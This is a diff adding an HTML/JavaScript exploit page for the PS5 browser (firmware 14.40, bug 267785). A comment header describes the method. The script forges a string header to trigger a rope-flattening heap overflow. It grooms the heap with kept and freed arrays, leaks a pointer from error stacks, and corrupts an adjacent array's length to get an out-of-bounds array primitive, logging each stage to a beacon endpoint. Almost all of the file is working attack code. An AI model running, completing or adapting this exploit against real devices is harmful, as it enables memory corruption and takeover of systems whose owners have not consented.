@@ -1,0 +1,144 @@
+<!--
+  p999 - byte-exact rope overflow -> OOB array on PS5 14.40 (same bug 267785).
+  Fake StringImpl with len = 16 + DELTA (DELTA=4188): view0 copies 4204 bytes
+  from ptr, then the N-16 char fiber ('W') is copied at buffer + 4204 ->
+  writes 4188 bytes past the end of the 49-page flatten buffer (20+N bytes,
+  4076 slack) -> 112 bytes into the next 49-page block.
+  Feng shui: 200 kept arrays src.slice(0, 25000) (49-page butterflies,
+  IndexingHeader at block+0x68) allocated BEFORE the groom; after HIT1 every
+  second one is freed, so a freed block is followed by a kept block (+0x31000).
+  If the HIT buffer lands in a freed block, block+0x68..0x6F = publicLength /
+  vectorLength = 0x57575757 -> array.length = 1465341783 -> OOB array.
+  Stops right after ARRAY-HIT (see LEAK-TO-ARW.md section 8 for what's next).
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p999 overflow -> OOB array (267785)</title></head>
+<body><pre id="log"></pre>
+<script>
+(function(){
+var L=document.getElementById('log');
+function emit(t,m){
+  var s=t+(m!==undefined?' '+m:''); L.textContent+=s+'\n';
+  try{var x=new XMLHttpRequest();x.open('GET','/beacon/P999-'+encodeURIComponent(s),false);x.send();}catch(e){}
+}
+window.onerror=function(m){emit('ERR',String(m).slice(0,140));};
+function q(name,def){
+  var m=new RegExp('[?&]'+name+'=([^&]*)').exec(location.search||'');
+  return m?decodeURIComponent(m[1]):def;
+}
+function hex(s){
+  var out='';
+  for(var i=0;i<s.length;i++){ var c=s.charCodeAt(i)&0xff; out+=(c<16?'0':'')+c.toString(16); }
+  return out;
+}
+function u32le(v){ return [v&255,(v>>>8)&255,(v>>>16)&255,(v>>>24)&255]; }
+function u64leBig(p){ var a=[]; for(var i=0;i<8;i++){ a.push(Number((p>>BigInt(8*i))&255n)); } return a; }
+function mkPrefix(len, ptrBig){
+  return String.fromCharCode.apply(null, u32le(1).concat(u32le(len>>>0)).concat(u64leBig(ptrBig)));
+}
+function leHexToBig(h){ var out='0x'; for(var i=h.length-2;i>=0;i-=2) out+=h.substr(i,2); return BigInt(out); }
+function hx(v){ return '0x'+v.toString(16); }
+var LO=BigInt('0x1000000000'), HI=BigInt('0x1008000000');
+function ptrLike(v){ return v>=LO && v<HI && (v&7n)===0n; }
+
+var N=parseInt(q('n','196608'),10)||196608;
+var MAXITER=parseInt(q('maxiter','12000'),10)||12000;
+var G=parseInt(q('g','220'),10)||0;
+var AL=parseInt(q('al','25000'),10)||25000;
+var WAVES=parseInt(q('waves','24'),10)||0;
+var ROUNDS=parseInt(q('rounds','2'),10)||0;
+var ANCHOR=parseInt(q('anchor','98304'),10)||0;
+var SCRUB=parseInt(q('scrub','64'),10)||0;
+var JITTER=parseInt(q('jitter','393216'),10)||0;
+var DELTA=parseInt(q('delta','4188'),10)||4188;
+var K=parseInt(q('keep','200'),10)||0;
+
+var prefix=mkPrefix(0,0n);
+emit('START','p999-v1 maxiter='+MAXITER+' delta='+DELTA+' keep='+K+' al='+AL+' jitter='+JITTER);
+try{ Error.stackTraceLimit=2; }catch(e){ emit('LIMIT-ERR',String(e).slice(0,80)); }
+
+var victim=new Array(8);
+for(var vi=0;vi<8;vi++) victim[vi]={v:vi};
+window.__P999_VICTIM=victim;
+window.__P999_FLAT='F'.repeat(64);
+
+/* kept arrays FIRST (before the groom) so the free pool stays pointer-filled */
+window.__P999_KEEP=[];
+try{
+  if(K>0){
+    var srcK=new Array(AL); srcK.fill({k:1});
+    for(var ki=0; ki<K; ki++) window.__P999_KEEP.push(srcK.slice(0, AL));
+    srcK=null;
+    emit('KEEP','n='+window.__P999_KEEP.length+' al='+AL);
+  }
+}catch(e){ emit('KEEP-ERR',String(e).slice(0,80)); }
+
+if(ANCHOR>0){ try{ window.__P999_ANCHOR='A'.repeat(ANCHOR); }catch(e){} }
+if(ROUNDS>0 && G>0){
+  for(var r=0; r<ROUNDS; r++){
+    var keep=[];
+    var src=new Array(AL); src.fill(victim);
+    for(var gi=0; gi<G; gi++) keep.push(src.slice(0, AL));
+    src=null; keep=null;
+    for(var w=0; w<WAVES; w++){ var junk=[]; for(var j=0;j<20000;j++) junk.push({a:j,b:victim}); junk=null; }
+    emit('GROOM-ROUND','r='+(r+1)+'/'+ROUNDS);
+  }
+}
+
+window.__P999_PREFIX=prefix;
+var makeOuterE=null, makeOuterW=null, makeOuter=null;
+try{
+  var srcE='return function () { arguments.callee.displayName = window.__P999_PREFIX + "E".repeat('+(N-16)+'); return (function () { arguments.callee.displayName = window.__P999_FLAT; return new Error(); })(); };';
+  var srcW='return function () { arguments.callee.displayName = window.__P999_PREFIX + "W".repeat('+(N-16)+'); return (function () { arguments.callee.displayName = window.__P999_FLAT; return new Error(); })(); };';
+  makeOuterE=new Function(srcE); makeOuterW=new Function(srcW); makeOuter=makeOuterE;
+}catch(e){ emit('FN-ERR',String(e).slice(0,120)); return; }
+function scrub(n, v){ if (n<=0) return v; return scrub(n-1, v+1); }
+
+var stage=1, P=0n, armedHits=0, freed=0;
+var iter, outer, err, s, normal, val, lastAt, nameStart;
+for(iter=0; iter<MAXITER; iter++){
+  outer=null; err=null; s='';
+  try{
+    outer=makeOuter();
+    err=outer();
+    if(SCRUB>0) scrub(SCRUB, 1);
+    if(JITTER>0){ var jr=(Math.imul(iter+1, 2654435761)>>>0)%JITTER; window.__P999_JUNK='j'.repeat(jr); }
+    s=err.stack||'';
+  }catch(e){ emit('ITER-ERR','iter='+iter+' '+String(e).slice(0,100)); break; }
+  normal=(s.indexOf(prefix)!==-1);
+  if(normal){ if((iter%20)===0) emit('PROGRESS','iter='+iter+' stage='+stage); continue; }
+
+  lastAt=s.lastIndexOf('@'); nameStart=lastAt-N;
+  var h16=hex(s.slice(Math.max(0,lastAt-16),lastAt));
+  val=hex(s.slice(nameStart, nameStart+16));
+
+  if(stage===1){
+    var p=leHexToBig(h16.slice(8,24));
+    emit('HIT1','iter='+iter+' w16='+h16+' p='+hx(p));
+    if(!ptrLike(p)){ emit('BAD-P',hx(p)); break; }
+    P=p;
+    var KEEP=window.__P999_KEEP;
+    freed=0;
+    for(var fi=1; fi<KEEP.length; fi+=2){ if(KEEP[fi]!==null){ KEEP[fi]=null; freed++; } }
+    emit('FREED','n='+freed+' kept='+(KEEP.length-freed));
+    makeOuter=makeOuterW;
+    prefix=mkPrefix(16+DELTA, P); window.__P999_PREFIX=prefix;
+    stage=3; emit('ARMED','len='+(16+DELTA)+' delta='+DELTA+' ptr=P fiber=W'); continue;
+  }
+  if(stage===3){
+    armedHits++;
+    var hits=0, hitIdx=-1, KK=window.__P999_KEEP;
+    for(var ii=0; ii<KK.length; ii++){
+      var arr=KK[ii];
+      if(arr===null) continue;
+      var ln=-1; try{ ln=arr.length; }catch(e){ ln=-2; }
+      if(ln!==AL){ hits++; hitIdx=ii; emit('ARRAY-HIT','idx='+ii+' len='+ln+' hex='+(ln>=0?hx(ln):'neg')); }
+    }
+    emit('KEEPSCAN','hit#'+armedHits+' iter='+iter+' hits='+hits+' val='+val);
+    if(hits>0){ window.__P999_OOB=KK[hitIdx]; emit('DONE','p999-array-hit'); return; }
+    continue;
+  }
+}
+emit('NOHIT','iter='+iter+' stage='+stage+' armedHits='+armedHits);
+emit('DONE','p999-nohit');
+})();
+</script></body></html>
